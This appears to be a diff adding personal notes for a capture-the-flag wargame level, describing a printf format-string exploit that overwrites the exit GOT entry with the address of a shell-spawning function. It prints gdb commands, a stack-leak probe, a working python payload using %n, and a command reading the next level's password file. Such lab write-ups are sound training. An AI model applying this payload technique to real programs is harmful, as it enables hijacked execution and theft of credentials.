@@ -1,0 +1,44 @@
+Aim:
+ bypassing the Non Executable stack *safety feature to prevent the
+  execcution of code on the stack
+
+
+*find Shell Function
+gdb
+info functions
+disass o
+
+function o that calls system(shell).
+redirect execution to it cos its not called
+
+*finding vulnerability
+
+disass n
+
+format string attack in printf
+allows to read and write memory
+
+*Find Exit Function Call and its Address
+
+gdb
+disass n
+
+*We trace the call to exit and find its address
+holds the actual address,we will overwrite this with the address of o
+
+disass 0x080483d0 (exit)
+
+
+x 0x08049838
+0x08049838 <exit@got.plt>
+
+*Leak stack (find input position)
+ Print stack values to locate where input lands in memory
+ python -c "print '\x38\x98\x04\x08' + '%x '*4" | ./level5
+
+* payload (overrride exit add with add of o)
+python -c "print('\x38\x98\x04\x08' + '%134513824x%4\$n')" > /tmp/payload5
+
+cat /tmp/payload5 - | ./level5
+
+cat /home/user/level6/.pass
